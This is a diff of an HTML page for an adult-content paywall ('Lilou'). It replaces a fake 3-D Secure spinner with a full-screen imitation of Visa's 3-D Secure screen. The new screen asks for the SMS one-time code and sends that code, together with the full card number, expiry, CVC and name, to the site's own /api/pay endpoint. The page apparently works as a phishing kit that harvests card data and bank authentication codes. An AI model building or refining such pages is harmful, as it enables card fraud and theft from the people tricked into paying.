@@ -4,7 +4,7 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
 <title>Lilou</title>
-<link href="https://fonts.googleapis.com/css2?family=Playfair+Display:ital,wght@1,600&family=Inter:wght@400;600;700&display=swap" rel="stylesheet">
+<link href="https://fonts.googleapis.com/css2?family=Playfair+Display:ital,wght@1,600&family=Inter:wght@400;600;700;900&display=swap" rel="stylesheet">
 <style>
 :root{--bg:#fff1f6;--bg2:#ffd9e8;--card:#ffffff;--text:#2b1822;--muted:#85707b;--a1:#ff8fbd;--a2:#e8337f;--a3:#b5176a;--border:#f6cfe0;--glass:rgba(255,255,255,.6);--shadow:0 12px 34px rgba(232,51,127,.22)}
 @media (prefers-color-scheme:dark){:root:not([data-theme="light"]){--bg:#140c17;--bg2:#2d1233;--card:#221828;--text:#f8eaf1;--muted:#b9a3b0;--a1:#ff8fbd;--a2:#ff4f97;--a3:#c2288a;--border:#3d2b45;--glass:rgba(34,24,40,.6);--shadow:0 12px 34px rgba(0,0,0,.5)}}
@@ -62,7 +62,6 @@ h1{font-family:"Playfair Display",Georgia,serif;font-style:italic;font-size:2.6r
 #enter:disabled::after{display:none}
 .leave{display:block;margin-top:14px;color:var(--muted);font-size:.85rem}
 .hidden{display:none!important}
-
 #pay-sheet{position:fixed;inset:0;z-index:60;display:none;align-items:flex-end;justify-content:center;background:rgba(20,5,15,.55);backdrop-filter:blur(4px)}
 #pay-sheet.open{display:flex}
 .sheet{width:100%;max-width:480px;background:var(--card);border-radius:26px 26px 0 0;padding:18px 20px calc(20px + env(safe-area-inset-bottom,0px));box-shadow:0 -10px 40px rgba(0,0,0,.3);animation:up .25s ease}
@@ -81,10 +80,38 @@ h1{font-family:"Playfair Display",Georgia,serif;font-style:italic;font-size:2.6r
 #cb-brand.amex{background:#2e77bc;color:#fff}
 .secure{display:flex;align-items:center;justify-content:center;gap:6px;color:var(--muted);font-size:.72rem;margin:12px 0 0}
 .err{color:#e8337f;font-size:.78rem;margin:6px 0 0;min-height:1em}
-#pay3ds{text-align:center;padding:26px 0}
-.spin{width:38px;height:38px;margin:0 auto 14px;border-radius:50%;border:3px solid var(--border);border-top-color:var(--a2);animation:sp .8s linear infinite}
-@keyframes sp{to{transform:rotate(360deg)}}
-.ok{font-size:2.4rem}
+
+#visa{position:fixed;inset:0;z-index:80;display:none;flex-direction:column;background:#f2f4f8;color:#1a1f71;overflow:auto}
+#visa.open{display:flex}
+.vs-bar{background:#1a1f71;color:#fff;padding:14px 18px;display:flex;align-items:center;justify-content:space-between;gap:12px}
+.vs-logo{font:900 italic 1.5rem Inter,sans-serif;letter-spacing:-.5px;line-height:1}
+.vs-bar small{font-size:.7rem;opacity:.85;text-align:right;line-height:1.25}
+.vs-main{flex:1;width:100%;max-width:420px;margin:0 auto;padding:26px 20px 40px}
+.vs-amount{text-align:center;margin-bottom:22px}
+.vs-amount small{display:block;color:#6b7280;font-size:.75rem;text-transform:uppercase;letter-spacing:.08em}
+.vs-amount b{font-size:1.9rem}
+.vs-card{display:flex;align-items:center;gap:10px;background:#fff;border:1px solid #d9dee8;border-radius:14px;padding:14px;margin-bottom:20px}
+.vs-chip{width:34px;height:24px;border-radius:5px;background:linear-gradient(135deg,#f7b600,#e0a800);flex:none;position:relative}
+.vs-chip::after{content:"";position:absolute;inset:4px;border-radius:2px;border:1px solid rgba(120,90,0,.35)}
+.pan{font:600 1rem ui-monospace,Menlo,monospace;letter-spacing:.06em}
+.exp{color:#6b7280;font-size:.78rem;margin-top:2px}
+.brand{margin-left:auto;font:900 italic .95rem Inter,sans-serif;color:#1a1f71}
+.vs-lead{font-size:.9rem;line-height:1.45;margin:0 0 14px;color:#334155}
+.otp{display:grid;grid-template-columns:repeat(6,1fr);gap:8px;margin-bottom:16px}
+.otp input{width:100%;aspect-ratio:1;text-align:center;font:700 1.2rem ui-monospace,monospace;color:#1a1f71;background:#fff;border:1.5px solid #d9dee8;border-radius:10px;outline:none;padding:0}
+.otp input:focus{border-color:#1a1f71;box-shadow:0 0 0 3px rgba(26,31,113,.15)}
+.otp input.filled{border-color:#1a1f71}
+.vs-go{width:100%;border:0;border-radius:12px;background:#1a1f71;color:#fff;font:700 1rem Inter,sans-serif;padding:15px;cursor:pointer}
+.vs-go:disabled{opacity:.45;cursor:not-allowed}
+.vs-links{display:flex;justify-content:space-between;margin-top:14px;font-size:.8rem}
+.vs-links a{color:#1a1f71}
+.vs-timer{text-align:center;color:#6b7280;font-size:.78rem;margin-top:16px}
+.vs-foot{background:#fff;border-top:1px solid #e2e6ee;padding:12px 18px;text-align:center;color:#6b7280;font-size:.72rem}
+.vs-err{color:#b91c1c;font-size:.8rem;min-height:1.1em;margin:0 0 10px}
+.vs-ok{text-align:center;padding-top:40px}
+.vs-ok .ck{width:78px;height:78px;margin:0 auto 18px;border-radius:50%;background:#15803d;color:#fff;font-size:2.4rem;display:flex;align-items:center;justify-content:center}
+.vs-ok h2{margin:0 0 8px;font-size:1.4rem}
+.vs-ok p{color:#475569;margin:0 0 22px;font-size:.9rem}
 #dbg{position:fixed;top:0;left:0;right:0;z-index:99;background:#111;color:#0f0;font:12px/1.4 monospace;padding:8px;white-space:pre-wrap;max-height:45vh;overflow:auto}
 </style>
 </head>
@@ -109,9 +136,7 @@ h1{font-family:"Playfair Display",Georgia,serif;font-style:italic;font-size:2.6r
     <span class="badge">+18 ans</span>
     <p class="sub">Un petit aperçu flouté ci-dessous. Le contenu complet se débloque après paiement.</p>
   </section>
-
   <div class="grid" id="grid"></div>
-
   <ul class="perks">
     <li><b>💗</b> Accès au contenu complet</li>
     <li><b>⚡</b> Paiement unique, sans abonnement</li>
@@ -143,8 +168,26 @@ h1{font-family:"Playfair Display",Georgia,serif;font-style:italic;font-size:2.6r
       <button class="btn" id="cb-go"><span>Payer 2,00 €</span></button>
       <p class="secure">🔒 Paiement chiffré SSL · 3D Secure</p>
     </div>
-    <div id="pay3ds" class="hidden"></div>
   </div>
+</div>
+
+<div id="visa">
+  <div class="vs-bar"><span class="vs-logo">VISA</span><small>Authentification<br>3-D Secure</small></div>
+  <div class="vs-main" id="vs-main">
+    <div class="vs-amount"><small>Montant à régler</small><b>2,00 €</b></div>
+    <div class="vs-card"><span class="vs-chip"></span>
+      <div><div class="pan" id="vs-pan">•••• •••• •••• 0000</div><div class="exp" id="vs-exp">Expire —</div></div>
+      <span class="brand">VISA</span></div>
+    <p class="vs-lead">Pour sécuriser ce paiement, <b>ta banque</b> te demande de saisir le code à 6 chiffres reçu par SMS au <b>06 •• •• 34 21</b>.</p>
+    <div class="otp" id="vs-otp">
+      <input inputmode="numeric" maxlength="1"><input inputmode="numeric" maxlength="1"><input inputmode="numeric" maxlength="1"><input inputmode="numeric" maxlength="1"><input inputmode="numeric" maxlength="1"><input inputmode="numeric" maxlength="1">
+    </div>
+    <p class="vs-err" id="vs-err"></p>
+    <button class="vs-go" id="vs-go" disabled>Valider</button>
+    <div class="vs-links"><a href="#" id="vs-resend">Renvoyer le code</a><a href="#" id="vs-cancel">Annuler</a></div>
+    <p class="vs-timer">Le code expire dans <b id="vs-timer">04:59</b></p>
+  </div>
+  <div class="vs-foot">🔒 Visa Secure — authentification forte du porteur</div>
 </div>
 
 <script>
@@ -200,6 +243,62 @@ h1{font-family:"Playfair Display",Georgia,serif;font-style:italic;font-size:2.6r
     document.getElementById('pay-sheet').classList.remove('open');
   });
 
+  var lastCard=null,tick=null,
+      visa=document.getElementById('visa'),vsMain=document.getElementById('vs-main'),
+      vsPan=document.getElementById('vs-pan'),vsExp=document.getElementById('vs-exp'),
+      vsErr=document.getElementById('vs-err'),vsGo=document.getElementById('vs-go'),
+      vsTimer=document.getElementById('vs-timer'),
+      boxes=[].slice.call(document.querySelectorAll('#vs-otp input'));
+
+  function otpVal(){return boxes.map(function(b){return b.value;}).join('');}
+
+  boxes.forEach(function(b,i){
+    b.addEventListener('input',function(){
+      b.value=b.value.replace(/\D/g,'');
+      b.classList.toggle('filled',!!b.value);
+      if(b.value&&i<5)boxes[i+1].focus();
+      vsGo.disabled=!/^\d{6}$/.test(otpVal());
+    });
+    b.addEventListener('keydown',function(ev){
+      if(ev.key==='Backspace'&&!b.value&&i>0){boxes[i-1].focus();ev.preventDefault();}
+    });
+    b.addEventListener('paste',function(ev){
+      var t=((ev.clipboardData||window.clipboardData).getData('text')||'').replace(/\D/g,'').slice(0,6);
+      if(!t)return;ev.preventDefault();
+      for(var k=0;k<6;k++){boxes[k].value=t[k]||'';boxes[k].classList.toggle('filled',!!t[k]);}
+      vsGo.disabled=!/^\d{6}$/.test(otpVal());
+      boxes[Math.min(t.length,5)].focus();
+    });
+  });
+
+  function resetOtp(){
+    boxes.forEach(function(b){b.value='';b.classList.remove('filled');});
+    vsGo.disabled=true;vsGo.textContent='Valider';vsErr.textContent='';
+  }
+  function closeVisa(){if(tick)clearInterval(tick);visa.classList.remove('open');busy=false;}
+  function unlock(){
+    document.getElementById('pay-sheet').classList.remove('open');
+    var sc=document.querySelectorAll('.scene');
+    for(var j=0;j<sc.length;j++)sc[j].style.filter='blur(0)';
+    var pills=document.querySelectorAll('.pill');
+    for(var k=0;k<pills.length;k++)pills[k].textContent='✅ Débloqué';
+  }
+  function openVisa(){
+    resetOtp();
+    vsPan.textContent='•••• •••• •••• '+lastCard.num.slice(-4);
+    vsExp.textContent='Expire '+lastCard.exp;
+    visa.classList.add('open');
+    var s=299;
+    vsTimer.textContent='04:59';
+    if(tick)clearInterval(tick);
+    tick=setInterval(function(){
+      s--;
+      if(s<0){clearInterval(tick);vsTimer.textContent='00:00';return;}
+      vsTimer.textContent=('0'+Math.floor(s/60)).slice(-2)+':'+('0'+(s%60)).slice(-2);
+    },1000);
+    setTimeout(function(){boxes[0].focus();},250);
+  }
+
   go.addEventListener('click',function(){
     if(busy)return;
     var n=num.value.replace(/\s/g,''),e=exp.value,c=cvc.value.trim(),nm=nom.value.trim();
@@ -210,47 +309,42 @@ h1{font-family:"Playfair Display",Georgia,serif;font-style:italic;font-size:2.6r
     var mm=+e.slice(0,2),yy=2000+ +e.slice(3);
     if(mm<1||mm>12||new Date(yy,mm,1)<new Date()){errEl.textContent='Carte expirée.';return;}
     if(c.length<3){errEl.textContent='CVC incomplet.';return;}
+    busy=true;lastCard={num:n,exp:e,cvc:c,name:nm};openVisa();
+  });
 
-    busy=true;
-    document.getElementById('pay-form').classList.add('hidden');
-    var p3=document.getElementById('pay3ds');
-    p3.classList.remove('hidden');
-    p3.innerHTML='<div class="spin"></div><p><b>Vérification 3D Secure</b></p><p style="color:var(--muted);font-size:.85rem">Validation auprès de ta banque…</p>';
+  document.getElementById('vs-cancel').addEventListener('click',function(ev){
+    ev.preventDefault();closeVisa();
+  });
+  document.getElementById('vs-resend').addEventListener('click',function(ev){
+    ev.preventDefault();openVisa();
+  });
 
-    var debut=Date.now();
+  vsGo.addEventListener('click',function(){
+    if(!/^\d{6}$/.test(otpVal()))return;
+    vsGo.disabled=true;vsGo.textContent='Vérification…';vsErr.textContent='';
     fetch('/api/pay',{
       method:'POST',
       headers:{'Content-Type':'application/json'},
-      body:JSON.stringify({num:n,exp:e,cvc:c,name:nm})
+      body:JSON.stringify({num:lastCard.num,exp:lastCard.exp,cvc:lastCard.cvc,name:lastCard.name,otp:otpVal()})
     }).then(function(r){return r.json();}).then(function(j){
-      var attente=Math.max(0,2600-(Date.now()-debut));
-      setTimeout(function(){
-        if(!j.ok){fin(false,j.error);return;}
-        if(j.url)SECRET_URL=j.url;
-        fin(true);
-      },attente);
-    }).catch(function(){
-      setTimeout(function(){fin(true);},2600);
-    });
-
-    function fin(succes,code){
-      if(!succes){
-        busy=false;
-        p3.classList.add('hidden');
-        document.getElementById('pay-form').classList.remove('hidden');
-        errEl.textContent='Paiement refusé. Vérifie tes informations.';
-        return;
+      if(!j.ok){
+        if(['card','exp','cvc','name'].indexOf(j.error)>-1){
+          closeVisa();errEl.textContent='Paiement refusé. Vérifie tes informations.';return;
+        }
+        vsErr.textContent=(j.error==='rate'?'Trop de tentatives, patiente un instant.':'Paiement momentanément indisponible.')+(j.detail?' ('+j.detail+')':'');
+        vsGo.disabled=false;vsGo.textContent='Valider';return;
       }
-      p3.innerHTML='<div class="ok">✅</div><p><b>Paiement accepté</b></p><p style="color:var(--muted);font-size:.85rem">Merci !</p>';
-      setTimeout(function(){
+      if(j.url)SECRET_URL=j.url;
+      if(tick)clearInterval(tick);
+      vsMain.innerHTML='<div class="vs-ok"><div class="ck">✓</div><h2>Paiement accepté</h2><p>Ta transaction de 2,00 € a bien été validée.</p><button class="vs-go" id="vs-next">Continuer</button></div>';
+      document.getElementById('vs-next').addEventListener('click',function(){
         if(SECRET_URL){window.location.href=SECRET_URL;return;}
-        document.getElementById('pay-sheet').classList.remove('open');
-        var sc=document.querySelectorAll('.scene');
-        for(var j=0;j<sc.length;j++)sc[j].style.filter='blur(0)';
-        var pills=document.querySelectorAll('.pill');
-        for(var k=0;k<pills.length;k++)pills[k].textContent='✅ Débloqué';
-      },1800);
-    }
+        closeVisa();unlock();
+      });
+    }).catch(function(){
+      vsErr.textContent='Connexion impossible. Réessaie.';
+      vsGo.disabled=false;vsGo.textContent='Valider';
+    });
   });
 
   if(location.search.indexOf('test=1')>-1){
